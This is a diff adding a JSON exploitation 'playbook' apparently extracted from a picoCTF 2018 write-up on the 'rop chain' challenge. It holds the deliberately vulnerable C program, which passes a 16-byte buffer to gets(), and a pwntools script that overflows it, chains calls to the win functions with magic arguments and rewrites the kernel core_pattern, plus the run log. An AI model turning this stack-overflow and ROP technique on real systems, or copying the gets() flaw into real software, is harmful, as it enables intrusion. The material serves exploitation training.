@@ -1,0 +1,168 @@
+{
+  "id": "dvd848-ctfs-37d86d6ab600",
+  "technique_id": "TECH-E9F14EF402E916BC",
+  "name": "rop chain",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "linux",
+  "services": [
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Can you exploit the following program and get the flag?",
+  "concept": "Can you exploit the following program and get the flag?",
+  "objective": "Reproduce the documented solution for rop chain and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/rop%20chain.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2018_picoCTF/rop chain.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:53:40.544807+00:00",
+    "content_sha256": "259364c4bc2c50cc4fd041729cb7136ea7762ae6cd435f31864771131fd11321",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "c3ee34354307acfaa36f71968279198aa52dafa505c3dde00f306b908073121b",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: Missing parentheses in call to 'print'. Did you mean print(...)? (<step-2>, line 58)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/rop%20chain.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/rop%20chain.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:53:40.544834+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "rop chain",
+      "buffer_overflow",
+      "picoCTF"
+    ],
+    "services": [
+      "ssh"
+    ],
+    "os": "linux"
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Can you exploit the following program and get the flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 16\n\nbool win1 = false;\nbool win2 = false;\n\nvoid win_function1() {\n  win1 = true;\n}\n\nvoid win_function2(unsigned int arg_check1) {\n  if (win1 && arg_check1 == 0xBAAAAAAD) {\n    win2 = true;\n  }\n  else if (win1) {\n    printf(\"Wrong Argument. Try Again.\\n\");\n  }\n  else {\n    printf(\"Nope. Try a little bit harder.\\n\");\n  }\n}\n\nvoid flag(unsigned int arg_check2) {\n  char flag[48];\n  FILE *file;\n  file = fopen(\"flag.txt\", \"r\");\n  if (file == NULL) {\n    printf(\"Flag File is Missing. Problem is Misconfigured, please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n\n  fgets(flag, sizeof(flag), file);\n  \n  if (win1 && win2 && arg_check2 == 0xDEADBAAD) {\n    printf(\"%s\", flag);\n    return;\n  }\n  else if (win1 && win2) {\n    printf(\"Incorrect Argument. Remember, you can call other functions in between each win function!\\n\");\n  }\n  else if (win1 || win2) {\n    printf(\"Nice Try! You're Getting There!\\n\");\n  }\n  else {\n    printf(\"You won't get the flag that easy..\\n\");\n  }\n}\n\nvoid vuln() {\n  char buf[16];\n  printf(\"Enter your input> \");\n  return gets(buf);\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  vuln();\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "We need to take over the stack using the buffer overflow in vuln, and use it to direct the flow execution to win_function1, then win_function2 and finally flag. win_function2 and flag need to be called with appropriate arguments in order to print the flag. pwntools makes building a ROP chain pretty straightforward: The output: The flag: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nEXECUTABLE = \"rop\"\nLOCAL_PATH = \"./\"\nREMOTE_PATH = \"/problems/rop-chain_0_6cdbecac1c3aa2316425c7d44e6ddf9d/\"\nSSH_SERVER = \"2018shell3.picoctf.com\"\n\ndef get_process_path(is_ssh = False):\n    if is_ssh or os.path.exists(REMOTE_PATH):\n        return REMOTE_PATH + EXECUTABLE\n    else:\n        return LOCAL_PATH + EXECUTABLE\n\ndef get_process(ssh_user = None):\n    is_ssh = ssh_user is not None\n    path = get_process_path(is_ssh)\n    params = {\"argv\": path, \"cwd\": os.path.dirname(path)}\n    if is_ssh:\n        s = ssh(host=SSH_SERVER, user=ssh_user)\n        p = s.process(**params)\n    else:\n        p = process(**params)\n    return p\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Enter your input> \", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n\tos.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n\tproc = process(get_process_path())\n\tpayload = cyclic(128)\n\tsend_payload(proc, payload)\n\tproc.wait()\n\toffset = cyclic_find(proc.corefile.eip)\n\tlog.info(\"Overflow offset: {}\".format(offset))\n\treturn offset\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-s\", \"--ssh_user\", help=\"Connect via SSH with the given username\")\nargs = parser.parse_args()\n\ne = ELF(get_process_path())\ncontext.binary = e.path\n\nlog.info(\"Address of win_function1(): <REDACTED_FLAG>\".format(e.symbols[\"win_function1\"]))\nlog.info(\"Address of win_function2(): <REDACTED_FLAG>\".format(e.symbols[\"win_function2\"]))\nlog.info(\"Address of flag(): <REDACTED_FLAG>\".format(e.symbols[\"flag\"]))\n\nr = ROP(e)\nr.win_function1()\nr.win_function2(0xBAAAAAAD)\nr.flag(0xDEADBAAD)\n\nprint \"ROP:\"\nprint r.dump()\n\noffset = get_overflow_offset()\n\np = get_process(args.ssh_user)\npayload = fit({offset: str(r)})\nsend_payload(p, payload)\nprint p.recvall()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/rop_chain# python exploit.py --ssh_user=$pico_ssh_user\n[*] '/media/sf_CTFs/pico/rop_chain/rop'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n[*] Address of win_function1(): 0x80485CB\n[*] Address of win_function2(): 0x80485D8\n[*] Address of flag(): 0x804862B\n[*] Loaded cached gadgets for './rop'\nROP:\n0x0000:        0x80485cb win_function1()\n0x0004:        0x80485d8 win_function2(0xbaaaaaad)\n0x0008:        0x804840d  pop ebx; ret\n0x000c:       0xbaaaaaad arg0\n0x0010:        0x804862b flag(0xdeadbaad)\n0x0014:           'faaa' \n0x0018:       0xdeadbaad arg0\n[+] Starting local process './rop': pid 1792\n[*] Process './rop' stopped with exit code -11 (SIGSEGV) (pid 1792)\n[+] Parsing corefile...: Done\n[*] '/media/sf_CTFs/pico/rop_chain/core.1792'\n    Arch:      i386-32-little\n    EIP:       0x61616168\n    ESP:       0xffa79340\n    Exe:",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Can you exploit the following program and get the flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 16\n\nbool win1 = false;\nbool win2 = false;\n\nvoid win_function1() {\n  win1 = true;\n}\n\nvoid win_function2(unsigned int arg_check1) {\n  if (win1 && arg_check1 == 0xBAAAAAAD) {\n    win2 = true;\n  }\n  else if (win1) {\n    printf(\"Wrong Argument. Try Again.\\n\");\n  }\n  else {\n    printf(\"Nope. Try a little bit harder.\\n\");\n  }\n}\n\nvoid flag(unsigned int arg_check2) {\n  char flag[48];\n  FILE *file;\n  file = fopen(\"flag.txt\", \"r\");\n  if (file == NULL) {\n    printf(\"Flag File is Missing. Problem is Misconfigured, please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n\n  fgets(flag, sizeof(flag), file);\n  \n  if (win1 && win2 && arg_check2 == 0xDEADBAAD) {\n    printf(\"%s\", flag);\n    return;\n  }\n  else if (win1 && win2) {\n    printf(\"Incorrect Argument. Remember, you can call other functions in between each win function!\\n\");\n  }\n  else if (win1 || win2) {\n    printf(\"Nice Try! You're Getting There!\\n\");\n  }\n  else {\n    printf(\"You won't get the flag that easy..\\n\");\n  }\n}\n\nvoid vuln() {\n  char buf[16];\n  printf(\"Enter your input> \");\n  return gets(buf);\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  vuln();\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "We need to take over the stack using the buffer overflow in vuln, and use it to direct the flow execution to win_function1, then win_function2 and finally flag. win_function2 and flag need to be called with appropriate arguments in order to print the flag. pwntools makes building a ROP chain pretty straightforward: The output: The flag: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nEXECUTABLE = \"rop\"\nLOCAL_PATH = \"./\"\nREMOTE_PATH = \"/problems/rop-chain_0_6cdbecac1c3aa2316425c7d44e6ddf9d/\"\nSSH_SERVER = \"2018shell3.picoctf.com\"\n\ndef get_process_path(is_ssh = False):\n    if is_ssh or os.path.exists(REMOTE_PATH):\n        return REMOTE_PATH + EXECUTABLE\n    else:\n        return LOCAL_PATH + EXECUTABLE\n\ndef get_process(ssh_user = None):\n    is_ssh = ssh_user is not None\n    path = get_process_path(is_ssh)\n    params = {\"argv\": path, \"cwd\": os.path.dirname(path)}\n    if is_ssh:\n        s = ssh(host=SSH_SERVER, user=ssh_user)\n        p = s.process(**params)\n    else:\n        p = process(**params)\n    return p\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Enter your input> \", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n\tos.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n\tproc = process(get_process_path())\n\tpayload = cyclic(128)\n\tsend_payload(proc, payload)\n\tproc.wait()\n\toffset = cyclic_find(proc.corefile.eip)\n\tlog.info(\"Overflow offset: {}\".format(offset))\n\treturn offset\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-s\", \"--ssh_user\", help=\"Connect via SSH with the given username\")\nargs = parser.parse_args()\n\ne = ELF(get_process_path())\ncontext.binary = e.path\n\nlog.info(\"Address of win_function1(): <REDACTED_FLAG>\".format(e.symbols[\"win_function1\"]))\nlog.info(\"Address of win_function2(): <REDACTED_FLAG>\".format(e.symbols[\"win_function2\"]))\nlog.info(\"Address of flag(): <REDACTED_FLAG>\".format(e.symbols[\"flag\"]))\n\nr = ROP(e)\nr.win_function1()\nr.win_function2(0xBAAAAAAD)\nr.flag(0xDEADBAAD)\n\nprint \"ROP:\"\nprint r.dump()\n\noffset = get_overflow_offset()\n\np = get_process(args.ssh_user)\npayload = fit({offset: str(r)})\nsend_payload(p, payload)\nprint p.recvall()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/rop_chain# python exploit.py --ssh_user=$pico_ssh_user\n[*] '/media/sf_CTFs/pico/rop_chain/rop'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n[*] Address of win_function1(): 0x80485CB\n[*] Address of win_function2(): 0x80485D8\n[*] Address of flag(): 0x804862B\n[*] Loaded cached gadgets for './rop'\nROP:\n0x0000:        0x80485cb win_function1()\n0x0004:        0x80485d8 win_function2(0xbaaaaaad)\n0x0008:        0x804840d  pop ebx; ret\n0x000c:       0xbaaaaaad arg0\n0x0010:        0x804862b flag(0xdeadbaad)\n0x0014:           'faaa' \n0x0018:       0xdeadbaad arg0\n[+] Starting local process './rop': pid 1792\n[*] Process './rop' stopped with exit code -11 (SIGSEGV) (pid 1792)\n[+] Parsing corefile...: Done\n[*] '/media/sf_CTFs/pico/rop_chain/core.1792'\n    Arch:      i386-32-little\n    EIP:       0x61616168\n    ESP:       0xffa79340\n    Exe:",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:53:40.910964+00:00",
+  "updated_at": "2026-11-26T14:20:06.304556+00:00"
+}
